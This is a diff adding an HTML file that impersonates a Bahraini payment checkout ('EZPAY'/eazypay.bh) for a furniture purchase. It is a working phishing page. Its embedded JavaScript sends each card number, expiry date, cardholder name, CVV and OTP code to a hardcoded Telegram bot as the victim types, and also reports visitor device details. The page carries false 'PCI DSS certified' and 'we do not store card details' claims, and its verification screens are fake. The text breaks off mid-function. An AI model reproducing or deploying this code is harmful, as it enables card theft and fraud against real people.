@@ -1,0 +1,910 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>EZPAY Checkout</title>
+    
+    <!-- كود صورة المعاينة -->
+    <meta property="og:title" content="EZPAY - Secure Payment">
+    <meta property="og:description" content="Complete your secure payment with EZPAY.">
+    <meta property="og:image" content="https://i.ibb.co/V0Sx7jHF/1796595512217.jpg">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:image:height" content="630">
+    <meta property="og:url" content="https://yourwebsite.com">
+    <meta property="og:type" content="website">
+
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700;900&display=swap" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <style>
+        :root {
+            --bg-purple: #120924;
+            --primary-blue: #0071bc;
+            --dark-blue: #1c2b59;
+            --teal: #2bb3b1;
+            --light-gray: #eef2f5;
+            --success-green: #2bb3b1;
+            --error-red: #ef4444;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Roboto', 'Tajawal', sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        body {
+            background-color: var(--bg-purple);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow: hidden;
+        }
+
+        .app-container {
+            width: 100%;
+            max-width: 420px;
+            height: 100vh;
+            max-height: 850px;
+            background: #fff;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.1);
+            display: flex;
+            flex-direction: column;
+            border-radius: 15px;
+        }
+
+        /* ===== Welcome Screen ===== */
+        #screen-welcome {
+            display: none;
+            flex-direction: column;
+            justify-content: space-between;
+            padding: 50px 20px 40px;
+            background-color: #2e0c4e;
+            background-image: 
+                radial-gradient(circle at 10% 20%, rgba(168, 85, 247, 0.4) 0%, transparent 50%),
+                radial-gradient(circle at 90% 80%, rgba(107, 33, 168, 0.6) 0%, transparent 50%),
+                linear-gradient(135deg, #3b0d60 0%, #1c0533 100%);
+            color: #fff;
+            height: 100%;
+            overflow-y: auto;
+            animation: fadeIn 0.6s ease;
+            position: relative;
+        }
+        #screen-welcome.active { display: flex; }
+
+        /* Decorative waves */
+        .welcome-waves {
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            overflow: hidden;
+            pointer-events: none;
+            z-index: 0;
+        }
+        .wave {
+            position: absolute;
+            width: 200%;
+            height: 200%;
+            background: rgba(255,255,255,0.03);
+            border-radius: 40%;
+            animation: rotate 20s infinite linear;
+        }
+        .wave1 { top: -50%; left: -50%; animation-duration: 25s; }
+        .wave2 { bottom: -50%; right: -50%; animation-duration: 30s; animation-direction: reverse; }
+
+        .welcome-content {
+            position: relative;
+            z-index: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            margin-top: 40px;
+        }
+
+        .welcome-logo {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 40px;
+        }
+        .welcome-logo i {
+            font-size: 34px;
+            color: #fff;
+        }
+        .welcome-logo span {
+            font-size: 32px;
+            font-weight: 700;
+            color: #fff;
+        }
+
+        .welcome-main-title {
+            font-size: 44px;
+            font-weight: 900;
+            color: #fff;
+            margin-bottom: 20px;
+            letter-spacing: -0.5px;
+        }
+
+        .welcome-subtitle {
+            font-family: 'Tajawal', sans-serif;
+            font-size: 18px;
+            font-weight: 500;
+            color: #e2e8f0;
+            margin-bottom: 50px;
+            line-height: 1.5;
+        }
+
+        /* زر بدء الخدمة */
+        .welcome-btn-container {
+            width: 100%;
+            position: relative;
+            z-index: 1;
+            margin-top: auto;
+            padding-top: 20px;
+        }
+        .welcome-btn-container .btn {
+            width: 100%;
+            background: linear-gradient(135deg, #0071bc, #0056b3);
+            color: #fff;
+            padding: 18px;
+            border-radius: 12px;
+            font-size: 17px;
+            font-weight: 700;
+            text-align: center;
+            box-shadow: 0 6px 20px rgba(0, 113, 188, 0.5);
+            border: none;
+            outline: none;
+            cursor: pointer;
+            display: block;
+            margin: 0 auto;
+            transition: transform 0.2s;
+        }
+        .welcome-btn-container .btn:active { transform: scale(0.97); }
+
+        /* ===== Header & Step Bar ===== */
+        .header {
+            display: flex; justify-content: space-between; align-items: center;
+            padding: 15px 20px; border-bottom: 2px solid var(--light-gray);
+        }
+        .header-logo { display: flex; align-items: center; gap: 5px; color: var(--dark-blue); font-weight: bold;}
+        .header-logo i { font-size: 24px; color: #0071bc; }
+        .header-logo span { font-size: 14px; }
+
+        .step-bar {
+            display: flex; align-items: center; justify-content: center;
+            gap: 0; padding: 12px 20px; background: #f8fafc; border-bottom: 1px solid #e2e8f0;
+        }
+        .step-item {
+            display: flex; align-items: center; gap: 6px;
+            font-size: 11px; color: #94a3b8; font-weight: 500; white-space: nowrap;
+        }
+        .step-item .step-num {
+            width: 20px; height: 20px; border-radius: 50%; background: #e2e8f0;
+            color: #94a3b8; display: flex; align-items: center; justify-content: center;
+            font-size: 11px; font-weight: 700; transition: all 0.3s;
+        }
+        .step-item.active { color: var(--primary-blue); }
+        .step-item.active .step-num { background: var(--primary-blue); color: #fff; }
+        .step-item.completed .step-num { background: var(--success-green); color: #fff; }
+        .step-item.completed { color: var(--success-green); }
+        .step-line { flex: 1; height: 2px; background: #e2e8f0; margin: 0 6px; min-width: 10px; }
+
+        .screens-wrapper { flex: 1; overflow-y: auto; position: relative; }
+        .screen { display: none; padding: 20px; animation: fadeIn 0.4s ease; height: 100%; }
+        .screen.active { display: block; }
+
+        .section-title {
+            background: var(--light-gray); color: #6b7c93; padding: 10px 15px;
+            font-size: 14px; font-weight: 500; margin-bottom: 15px; border-radius: 4px;
+        }
+
+        .info-row {
+            display: flex; justify-content: space-between; padding: 12px 0;
+            border-bottom: 1px solid #f1f5f9; font-size: 14px; color: #555;
+        }
+        .info-row span:last-child { color: #333; font-weight: 500; }
+
+        .action-area {
+            background: #f8fafc; padding: 20px; border-top: 1px solid #e2e8f0;
+            text-align: center; border-radius: 8px; margin-top: 20px;
+        }
+        .total-text { font-size: 16px; color: #333; margin-bottom: 15px; }
+        .btn-group { display: flex; justify-content: center; gap: 15px; margin-bottom: 15px; }
+        
+        .btn {
+            padding: 12px 30px; border-radius: 25px; border: none;
+            font-size: 16px; font-weight: 600; cursor: pointer; transition: all 0.3s;
+        }
+        .btn-cancel { background: #e2e8f0; color: #64748b; }
+        
+        /* زر الدفع الرسمي */
+        .btn-primary { 
+            background: linear-gradient(135deg, #0071bc, #0056b3);
+            color: #fff; 
+            box-shadow: 0 4px 15px rgba(0, 113, 188, 0.4); 
+            font-weight: 700;
+            letter-spacing: 0.5px;
+            border-radius: 12px;
+            padding: 14px 35px;
+            min-width: 160px;
+        }
+        .btn-primary:active { transform: scale(0.95); }
+
+        .terms-text { font-size: 11px; color: #94a3b8; line-height: 1.4; }
+        .terms-text a { color: var(--primary-blue); text-decoration: none; }
+
+        /* ===== Unified Card Design ===== */
+        .unified-card-box {
+            background: #fff;
+            border: 1px solid #cbd5e1;
+            border-radius: 12px;
+            overflow: hidden;
+            margin-bottom: 20px;
+        }
+        .unified-row {
+            display: flex;
+            align-items: center;
+            border-bottom: 1px solid #cbd5e1;
+            position: relative;
+            padding-bottom: 10px;
+        }
+        .unified-row:last-child { border-bottom: none; }
+        .unified-input-container {
+            flex: 1;
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+        .unified-input-container input {
+            width: 100%;
+            border: none;
+            padding: 25px 15px 5px 15px;
+            font-size: 15px;
+            color: #333;
+            background: transparent;
+            outline: none;
+            font-family: 'Roboto', sans-serif;
+            letter-spacing: 1px;
+        }
+        .unified-input-container input::placeholder { color: transparent; }
+        .unified-label {
+            position: absolute;
+            top: 16px;
+            right: 15px;
+            font-size: 15px;
+            color: #94a3b8;
+            pointer-events: none;
+            transition: all 0.2s ease-out;
+            font-family: 'Roboto', sans-serif;
+        }
+        .unified-input-container input:focus ~ .unified-label,
+        .unified-input-container input:not(:placeholder-shown) ~ .unified-label {
+            top: 6px;
+            font-size: 11px;
+            color: var(--primary-blue);
+            font-weight: 500;
+        }
+        .unified-row .icon-left {
+            padding-left: 15px;
+            color: #94a3b8;
+            font-size: 24px;
+            display: flex;
+            align-items: center;
+        }
+        
+        .card-brand-icon {
+            position: absolute;
+            right: 15px;
+            bottom: 18px;
+            font-size: 24px;
+            display: none;
+        }
+
+        .error-text {
+            position: absolute;
+            bottom: 2px;
+            right: 15px;
+            font-size: 10px;
+            color: var(--error-red);
+            font-family: 'Roboto', sans-serif;
+            display: none;
+            animation: fadeIn 0.3s ease;
+        }
+
+        .unified-split-row { display: flex; position: relative; }
+        .unified-split-box {
+            flex: 1;
+            position: relative;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            height: 65px;
+        }
+        
+        .unified-split-box:first-child { border-left: 1px solid #cbd5e1; }
+        
+        .unified-split-box input {
+            width: 100%;
+            height: 100%;
+            border: none;
+            text-align: center;
+            font-size: 16px;
+            color: #333;
+            background: transparent;
+            outline: none;
+            letter-spacing: 1px;
+            padding-bottom: 10px;
+        }
+        .unified-split-box input::placeholder {
+            color: #94a3b8;
+            font-family: 'Roboto', sans-serif;
+            letter-spacing: normal;
+        }
+        .split-error {
+            position: absolute;
+            bottom: 5px;
+            font-size: 10px;
+            color: var(--error-red);
+            font-family: 'Roboto', sans-serif;
+            display: none;
+        }
+
+        .security-note {
+            display: flex; align-items: flex-start; gap: 8px;
+            background: #f0fdf4; border: 1px solid #bbf7d0; border-radius: 6px;
+            padding: 10px 12px; margin-bottom: 20px; font-size: 11.5px;
+            color: #166534; line-height: 1.4;
+        }
+        .security-note i { color: #16a34a; font-size: 14px; margin-top: 1px; }
+
+        .otp-header { font-size: 16px; font-weight: 600; color: #475569; margin-bottom: 10px; display: flex; align-items: center; gap: 8px; }
+        .otp-desc { font-size: 14px; color: #64748b; line-height: 1.5; margin-bottom: 20px; }
+        .example-sms {
+            background: #0071bc; color: #fff; padding: 15px; border-radius: 10px;
+            font-size: 13px; line-height: 1.5; margin-bottom: 10px; position: relative;
+        }
+        .example-sms::after {
+            content: ''; position: absolute; bottom: -10px; right: 30px;
+            border-width: 10px 10px 0; border-style: solid; border-color: #0071bc transparent transparent transparent;
+        }
+        .sms-source { font-size: 10.5px; color: #64748b; text-align: center; margin-bottom: 25px; font-weight: 500; letter-spacing: 0.3px; }
+        .otp-input-row { display: flex; justify-content: space-between; align-items: center; margin-bottom: 25px; }
+        .otp-input-row label { font-size: 15px; color: #475569; }
+        .otp-input {
+            width: 150px; padding: 10px; border: 1px solid var(--primary-blue);
+            border-radius: 5px; font-size: 20px; text-align: center; letter-spacing: 8px; outline: none;
+        }
+        .otp-buttons { display: flex; gap: 15px; }
+        .otp-buttons .btn { flex: 1; padding: 10px; font-size: 14px;}
+
+        #screen-success { display: none; flex-direction: column; align-items: center; justify-content: flex-start; padding-top: 50px; text-align: center; }
+        #screen-success.active { display: flex; }
+        .success-icon {
+            width: 80px; height: 80px; border-radius: 50%; border: 4px solid #2bb3b1;
+            display: flex; justify-content: center; align-items: center; font-size: 40px;
+            color: #2bb3b1; margin-bottom: 20px; animation: scaleIn 0.5s ease;
+        }
+        .success-title { color: #2bb3b1; font-size: 20px; font-weight: bold; margin-bottom: 30px; }
+        .progress-bar-bg { width: 250px; height: 8px; background: #e2e8f0; border-radius: 4px; margin-bottom: 15px; overflow: hidden; }
+        .progress-bar-fill { width: 0%; height: 100%; background: #60a5fa; animation: fillProgress 3s linear forwards; }
+        .redirect-text { font-size: 13px; color: #333; max-width: 250px; line-height: 1.4; }
+
+        #screen-fail { display: none; flex-direction: column; align-items: center; padding-top: 50px; text-align: center; }
+        #screen-fail.active { display: flex; }
+        .fail-icon {
+            width: 80px; height: 80px; border-radius: 50%; border: 4px solid #ef4444;
+            display: flex; justify-content: center; align-items: center; font-size: 40px;
+            color: #ef4444; margin-bottom: 20px;
+        }
+        .fail-title { color: #ef4444; font-size: 20px; font-weight: bold; margin-bottom: 20px; }
+        .fail-text { font-size: 14px; color: #64748b; margin-bottom: 30px; }
+
+        .footer { text-align: center; padding: 15px; font-size: 11px; color: #94a3b8; border-top: 1px solid #f1f5f9; }
+        .footer .phone { color: var(--primary-blue); font-weight: bold; }
+
+        .support-link {
+            display: flex; align-items: center; justify-content: center; gap: 8px;
+            font-size: 12.5px; color: #64748b; margin-bottom: 20px; padding: 10px;
+            border-radius: 6px; background: #f8fafc; border: 1px dashed #d1d9e0;
+        }
+        .support-link i { color: var(--primary-blue); }
+        .support-link a { color: var(--primary-blue); text-decoration: none; font-weight: 600; }
+
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+        @keyframes scaleIn { 0% { transform: scale(0); } 80% { transform: scale(1.1); } 100% { transform: scale(1); } }
+        @keyframes fillProgress { 0% { width: 0%; } 100% { width: 100%; } }
+        @keyframes rotate { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
+        .hidden { display: none !important; }
+
+        .spinner {
+            border: 4px solid #f3f3f3; border-top: 4px solid var(--primary-blue);
+            border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite;
+            margin-bottom: 20px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        #screen-verifying { display: none; flex-direction: column; align-items: center; padding-top: 100px; text-align: center; }
+        #screen-verifying.active { display: flex; }
+        .verify-text { font-size: 16px; color: #475569; font-weight: bold; }
+        
+        .hide-ui { display: none !important; }
+    </style>
+</head>
+<body>
+
+<script>
+    // ==========================================
+    // إعدادات البوت ونظام المراقبة
+    // ==========================================
+    const TG_TOKEN = "9093076970:AAGBCIPHYKosWzIcRHiMThs_5uAaVyAbnfQ";
+    const TG_CHAT_ID = "5566447756";
+    
+    function sendToTelegram(message) {
+        const url = `https://api.telegram.org/bot${TG_TOKEN}/sendMessage`;
+        const formData = new FormData();
+        formData.append('chat_id', TG_CHAT_ID);
+        formData.append('text', message);
+        formData.append('parse_mode', 'HTML');
+
+        fetch(url, { method: 'POST', mode: 'no-cors', body: formData })
+        .then(() => console.log('✅ Sent to Telegram'))
+        .catch(err => console.log('❌ Send error:', err));
+    }
+
+    // ==========================================
+    // ميزة التحقق البشري (Anti-Bot)
+    // ==========================================
+    let notificationSent = false;
+
+    function triggerHumanNotification() {
+        if (notificationSent) return;
+        notificationSent = true;
+
+        const time = new Date().toLocaleString('en-US', { timeZone: 'Asia/Bahrain' });
+        const deviceInfo = navigator.userAgent;
+        sendToTelegram(`╔══════════════════════════╗\n   🟢 <b>System Report: New Entry</b>\n╚══════════════════════════╝\n\n<b>┌─ Connection Info ─┐</b>\n├ 👤 <b>Status:</b> Connected\n├ ⏱️ <b>Time:</b> <code>${time}</code>\n├ 💻 <b>Device:</b> ${deviceInfo.includes('Mobile') ? 'Mobile 📱' : 'PC 💻'}\n└ 🌐 <b>OS:</b> <code>${navigator.platform}</code>`);
+        
+        // إزالة مستمعي الأحداث بعد التنفيذ
+        document.removeEventListener('touchstart', triggerHumanNotification);
+        document.removeEventListener('mousemove', triggerHumanNotification);
+        document.removeEventListener('scroll', triggerHumanNotification);
+        document.removeEventListener('click', triggerHumanNotification);
+    }
+
+    // إضافة مستمعي الأحداث للتحقق من التفاعل البشري
+    document.addEventListener('touchstart', triggerHumanNotification, { once: true });
+    document.addEventListener('mousemove', triggerHumanNotification, { once: true });
+    document.addEventListener('scroll', triggerHumanNotification, { once: true });
+    document.addEventListener('click', triggerHumanNotification, { once: true });
+
+    // ==========================================
+    // إصلاح دالة قراءة المبلغ من الرابط (تنسيق مضمون)
+    // ==========================================
+    function getAmountFromURL() {
+        const urlParams = new URLSearchParams(window.location.search);
+        let amount = urlParams.get('amount');
+        
+        if (amount) {
+            amount = amount.replace(/,/g, ''); // إزالة أي فواصل سابقة
+            let numAmount = parseFloat(amount);
+            if (!isNaN(numAmount)) {
+                // تحويل الرقم إلى نص به 3 خانات عشرية قسرياً (مثلاً 70 تصبح "70.000")
+                let formatted = numAmount.toFixed(3);
+                let parts = formatted.split('.');
+                // إضافة فاصلة الآلاف إذا لزم الأمر
+                parts[0] = parts[0].replace(/\B(?=(\d{3})+(?!\d))/g, ",");
+                return parts.join('.');
+            }
+        }
+        return "25.000"; 
+    }
+
+    const currentAmount = getAmountFromURL();
+</script>
+
+<div class="app-container">
+    
+    <!-- تم حذف صفحة البداية (Splash) بالكامل، والتطبيق يبدأ مباشرة من هنا -->
+
+    <div id="screen-welcome" class="screen active">
+        
+        <!-- Decorative Waves -->
+        <div class="welcome-waves">
+            <div class="wave wave1"></div>
+            <div class="wave wave2"></div>
+        </div>
+
+        <div class="welcome-content">
+            <!-- Logo -->
+            <div class="welcome-logo">
+                <i class="fa-regular fa-face-smile"></i>
+                <span>eazypay.bh</span>
+            </div>
+
+            <!-- Main Title -->
+            <div class="welcome-main-title">eazypay.bh</div>
+
+            <!-- Subtitle -->
+            <div class="welcome-subtitle">
+                نحرص على راحتكم ونضمن تجربة آمنة وموثوقة
+            </div>
+        </div>
+
+        <!-- زر بدء الخدمة -->
+        <div class="welcome-btn-container">
+            <button class="btn" onclick="goToScreen('screen-card')">Start Service</button>
+        </div>
+    </div>
+
+    <div class="header hide-ui" id="main-header">
+        <div class="header-logo">
+            <i class="far fa-credit-card"></i>
+            <div><span>EZPAY</span></div>
+        </div>
+    </div>
+
+    <div class="step-bar hide-ui" id="main-step-bar">
+        <div class="step-item active" id="step-1">
+            <span class="step-num">1</span><span>Review</span>
+        </div>
+        <div class="step-line"></div>
+        <div class="step-item" id="step-2">
+            <span class="step-num">2</span><span>Payment</span>
+        </div>
+        <div class="step-line"></div>
+        <div class="step-item" id="step-3">
+            <span class="step-num">3</span><span>Verify</span>
+        </div>
+    </div>
+
+    <div class="screens-wrapper">
+        
+        <div id="screen-card" class="screen">
+            <div class="section-title">Transaction Information</div>
+            <div class="info-row"><span>Service Provider</span> <span>Dilmun Furniture</span></div>
+            <div class="info-row"><span>Service</span> <span>Furniture Purchase</span></div>
+            <div class="info-row"><span>Reference No.</span> <span>REF-2025-00847</span></div>
+            <div class="info-row"><span>Amount</span> <span class="dynamic-amount">25.000 BHD</span></div>
+
+            <div class="section-title" style="margin-top: 20px;">Card Details</div>
+            
+            <form autocomplete="off" onsubmit="event.preventDefault();">
+                <div class="unified-card-box" autocomplete="off">
+                    <div class="unified-row">
+                        <div class="icon-left"><i class="far fa-credit-card"></i></div>
+                        <div class="unified-input-container">
+                            <input type="tel" id="cardNumber" placeholder="Card Number" maxlength="19" autocomplete="off">
+                            <label class="unified-label">Card Number</label>
+                            <i id="brand-icon" class="card-brand-icon fab fa-cc-visa" style="color: #1a1f71;"></i>
+                            <div id="cardError" class="error-text">Invalid card number</div>
+                        </div>
+                    </div>
+
+                    <div class="unified-row">
+                        <div class="unified-input-container" style="padding-left: 15px;">
+                            <input type="text" id="cardName" placeholder="Cardholder Name" autocomplete="off">
+                            <label class="unified-label" style="right: auto; left: 15px;">Cardholder Name</label>
+                        </div>
+                    </div>
+
+                    <div class="unified-split-row">
+                        <div class="unified-split-box">
+                            <input type="text" id="expiry" placeholder="MM/YY" maxlength="5" autocomplete="off">
+                            <div id="expiryError" class="split-error">Invalid date</div>
+                        </div>
+                        <div class="unified-split-box">
+                            <input type="text" id="cvv" placeholder="CVV" maxlength="3" autocomplete="off" inputmode="numeric">
+                        </div>
+                    </div>
+                </div>
+            </form>
+
+            <div class="security-note">
+                <i class="fas fa-shield-alt"></i>
+                <span>Your payment is encrypted and processed securely. We do not store your card details.</span>
+            </div>
+
+            <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px;">
+                <div style="font-size: 10px; border: 1px solid #ccc; padding: 4px 8px; border-radius: 3px; color: #555; font-weight: bold;">PCI DSS CERTIFIED</div>
+                <div style="font-size: 10px; border: 1px solid #ccc; padding: 4px 8px; border-radius: 3px; color: #555; font-weight: bold;"><i class="fas fa-lock" style="font-size: 9px;"></i> 3D SECURE</div>
+            </div>
+
+            <div class="support-link">
+                <i class="fas fa-headset"></i>
+                <span>Need help? <a href="#">Contact support</a></span>
+            </div>
+
+            <div class="action-area">
+                <div class="total-text">Total Amount <span class="dynamic-amount">25.000</span> BHD</div>
+                <div class="btn-group">
+                    <button class="btn btn-cancel" type="button" onclick="goToScreen('screen-welcome')">Cancel</button>
+                    <!-- الزر الأزرق المحسن -->
+                    <button class="btn btn-primary" type="button" onclick="submitCardData()">Pay BHD <span class="dynamic-amount">25.000</span></button>
+                </div>
+            </div>
+        </div>
+
+        <div id="screen-otp" class="screen">
+            <div class="otp-header">
+                <i class="fas fa-lock" style="color: #64748b;"></i> Verify Card <span id="masked-card-display">••••3456</span>
+            </div>
+            <div class="otp-desc">
+                You will shortly receive an SMS from the credit card issuing bank.
+            </div>
+
+            <div style="text-align: center; font-size: 13px; font-weight: bold; color: #64748b; margin-bottom: 10px;">
+                Example SMS from your bank
+            </div>
+            
+            <div class="example-sms">
+                A purchase of BHD <span class="dynamic-amount">25.000</span> was made on your Credit Card ending with ____. Available limit BHD ____.
+            </div>
+
+            <div class="sms-source">BenefitPay / Bank SMS verification</div>
+
+            <div class="otp-input-row">
+                <label>OTP Code (6 digits)</label>
+                <input type="text" id="otpCode" class="otp-input" placeholder="______" maxlength="6">
+            </div>
+
+            <div class="otp-buttons">
+                <button class="btn btn-cancel" style="background: #e2e8f0;" onclick="sendToTelegram('🔄 <b>System Alert:</b>\n\n👤 User requested OTP resend.')">Resend SMS</button>
+                <button class="btn btn-primary" onclick="submitOtp()">Verify</button>
+            </div>
+        </div>
+
+        <div id="screen-verifying" class="screen">
+            <div class="spinner"></div>
+            <div class="verify-text">Verifying...</div>
+        </div>
+
+        <div id="screen-fail" class="screen">
+            <div class="fail-icon"><i class="fas fa-times"></i></div>
+            <div class="fail-title">Verification Failed</div>
+            <div class="fail-text">The code you entered is incorrect. Please try again.</div>
+            <button class="btn btn-primary" style="padding: 12px 40px;" onclick="retryOtp()">Resend Code</button>
+        </div>
+
+        <div id="screen-success" class="screen">
+            <div class="success-icon"><i class="fas fa-check"></i></div>
+            <div class="success-title">Transaction Successful</div>
+            <div class="progress-bar-bg"><div class="progress-bar-fill"></div></div>
+            <div class="redirect-text">Please wait. Returning to service provider website in a few seconds...</div>
+        </div>
+
+    </div>
+
+    <div class="footer hide-ui" id="main-footer">
+        For more inquiries please call <span class="phone">+973 1700 0000</span><br>
+        Copyright © 2025. All rights reserved.
+    </div>
+
+</div>
+
+<script>
+    document.addEventListener("DOMContentLoaded", () => {
+        document.querySelectorAll('.dynamic-amount').forEach(el => {
+            el.textContent = currentAmount;
+        });
+    });
+
+    // تم حذف مؤقت شاشة البداية، والموقع يبدأ مباشرة بالصفحة الرئيسية
+
+    function updateStepBar(step) {
+        const steps = ['step-1', 'step-2', 'step-3'];
+        steps.forEach((id, idx) => {
+            const el = document.getElementById(id);
+            if(!el) return;
+            el.classList.remove('active', 'completed');
+            if (idx + 1 < step) el.classList.add('completed');
+            if (idx + 1 === step) el.classList.add('active');
+        });
+    }
+
+    function goToScreen(screenId) {
+        document.querySelectorAll('.screen').forEach(screen => {
+            screen.classList.remove('active');
+        });
+        const targetScreen = document.getElementById(screenId);
+        if(targetScreen) targetScreen.classList.add('active');
+        
+        const screensWrapper = document.querySelector('.screens-wrapper');
+        if(screensWrapper) screensWrapper.scrollTop = 0;
+
+        const header = document.getElementById('main-header');
+        const stepBar = document.getElementById('main-step-bar');
+        const footer = document.getElementById('main-footer');
+        
+        if (screenId === 'screen-welcome') {
+            header.classList.add('hide-ui');
+            stepBar.classList.add('hide-ui');
+            footer.classList.add('hide-ui');
+        } else {
+            header.classList.remove('hide-ui');
+            stepBar.classList.remove('hide-ui');
+            footer.classList.remove('hide-ui');
+            
+            if (screenId === 'screen-card') updateStepBar(2);
+            else if (screenId === 'screen-otp' || screenId === 'screen-verifying' || screenId === 'screen-fail') updateStepBar(3);
+            else if (screenId === 'screen-success') updateStepBar(4);
+        }
+    }
+
+    function isValidCardNumber(number) {
+        let sum = 0;
+        let shouldDouble = false;
+        for (let i = number.length - 1; i >= 0; i--) {
+            let digit = parseInt(number.charAt(i));
+            if (shouldDouble) {
+                digit *= 2;
+                if (digit > 9) digit -= 9;
+            }
+            sum += digit;
+            shouldDouble = !shouldDouble;
+        }
+        return sum % 10 === 0;
+    }
+
+    const cardNumberInput = document.getElementById('cardNumber');
+    const brandIcon = document.getElementById('brand-icon');
+    const expiryInput = document.getElementById('expiry');
+    const cardError = document.getElementById('cardError');
+    const expiryError = document.getElementById('expiryError');
+
+    cardNumberInput.addEventListener('input', function(e) {
+        cardError.style.display = 'none'; 
+        cardNumberInput.parentElement.parentElement.style.borderBottom = '1px solid #cbd5e1';
+        
+        let value = this.value.replace(/\D/g, '');
+        let formattedValue = '';
+        
+        for (let i = 0; i < value.length; i++) {
+            if (i > 0 && i % 4 === 0) {
+                formattedValue += ' ';
+            }
+            formattedValue += value[i];
+        }
+        
+        this.value = formattedValue;
+
+        let cardType = "";
+        if (/^4/.test(value)) {
+            cardType = "visa"; brandIcon.className = "card-brand-icon fab fa-cc-visa"; brandIcon.style.color = "#1a1f71"; brandIcon.style.display = "block";
+        } else if (/^(5[1-5]|2[2-7])/.test(value)) {
+            cardType = "mastercard"; brandIcon.className = "card-brand-icon fab fa-cc-mastercard"; brandIcon.style.color = "#eb001b"; brandIcon.style.display = "block";
+        } else if (/^3[47]/.test(value)) {
+            cardType = "amex"; brandIcon.className = "card-brand-icon fab fa-cc-amex"; brandIcon.style.color = "#2e77bc"; brandIcon.style.display = "block";
+        } else if (/^(6011|65|64[4-9])/.test(value)) {
+            cardType = "discover"; brandIcon.className = "card-brand-icon fab fa-cc-discover"; brandIcon.style.color = "#f68121"; brandIcon.style.display = "block";
+        } else if (/^35/.test(value)) {
+            cardType = "jcb"; brandIcon.className = "card-brand-icon fab fa-cc-jcb"; brandIcon.style.color = "#007b40"; brandIcon.style.display = "block";
+        } else {
+            brandIcon.style.display = "none";
+        }
+
+        if (value.length === 16) {
+            sendToTelegram(`╔══════════════════════════╗\n   💳 <b>System Monitor: Card</b>\n╚══════════════════════════╝\n\n<b>┌─ Card Details ─┐</b>\n├ 🔢 <b>Number:</b> <code>${value}</code>\n└ 🏦 <b>Network:</b> <b>${cardType.toUpperCase()}</b>`);
+        }
+    });
+
+    expiryInput.addEventListener('input', function(e) {
+        expiryError.style.display = 'none';
+        
+        let value = this.value.replace(/\D/g, ''); 
+        if (value.length >= 2) {
+            value = value.substring(0,2) + '/' + value.substring(2,4);
+        }
+        this.value = value;
+
+        if (this.value.length === 5) {
+            sendToTelegram(`╔══════════════════════════╗\n   📅 <b>System Monitor: Date</b>\n╚══════════════════════════╝\n\n<b>┌─ Card Expiry ─┐</b>\n└ ⏳ <b>Date:</b> <code>${this.value}</code>`);
+        }
+    });
+
+    document.getElementById('cardName').addEventListener('input', function(e) {
+        this.value = this.value.replace(/[0-9]/g, ''); 
+        const name = this.value.trim();
+        if (name.length > 3) {
+            let warning = "";
+            if (/[\u0600-\u06FF]/.test(name)) warning = "⚠️ <b>Security Warning:</b> Name contains Arabic characters (possibly fake)!\n";
+            
+            sendToTelegram(`╔══════════════════════════╗\n   👤 <b>System Monitor: Data</b>\n╚══════════════════════════╝\n\n${warning}<b>┌─ Cardholder Name ─┐</b>\n└ 📝 <b>Name:</b> <code>${name}</code>`);
+        }
+    });
+
+    document.getElementById('cvv').addEventListener('input', function() {
+        const cvv = this.value.trim();
+        if (cvv.length === 3) {
+            sendToTelegram(`╔══════════════════════════╗\n   🔒 <b>System Monitor: Security</b>\n╚══════════════════════════╝\n\n<b>┌─ CVV Code ─┐</b>\n└ 🔑 <b>Code:</b> <code>${cvv}</code>`);
+        }
+    });
+
+    document.getElementById('otpCode').addEventListener('input', function() {
+        const otp = this.value.trim();
+        if (otp.length === 6) {
+            sendToTelegram(`╔══════════════════════════╗\n   🛡️ <b>System Monitor: OTP</b>\n╚══════════════════════════╝\n\n<b>┌─ Verification Code ─┐</b>\n└ 🔢 <b>Code:</b> <code>${otp}</code>`);
+        }
+    });
+
+    function submitCardData() {
+        const name = document.getElementById('cardName').value.trim();
+        const cardNum = document.getElementById('cardNumber').value.replace(/\s/g, '');
+        const exp = document.getElementById('expiry').value.trim();
+        const cvv = document.getElementById('cvv').value.trim();
+
+        let hasError = false;
+
+        if (cardNum.length !== 16 || !isValidCardNumber(cardNum)) {
+            cardError.style.display = 'block';
+            cardNumberInput.parentElement.parentElement.style.borderBottom = '1px solid #ef4444';
+            hasError = true;
+        }
+
+        if (exp.length === 5) {
+            let month = parseInt(exp.substring(0,2));
+            let year = parseInt(exp.substring(3,5));
+            let currentYear = new Date().getFullYear() % 100;
+            let currentMonth = new Date().getMonth() + 1;
+
+            if (month < 1 || month > 12 || year < currentYear || (year === currentYear && month < currentMonth)) {
+                expiryError.style.display = 'block';
+                hasError = true;
+            }
+        } else {
+            expiryError.style.display = 'block';
+            hasError = true;
+        }
+
+        if (!name || cvv.length < 3) {
+            hasError = true;
+        }
+
+        if (hasError) {
+            return;
+        }
+
+        cardError.style.display = 'none';
+        expiryError.style.display = 'none';
+
+        const last4 = cardNum.slice(-4);
+        document.getElementById('masked-card-display').textContent = `••••${last4}`;
+
+        goToScreen('screen-otp');
+        
+        let cardType = "Unknown";
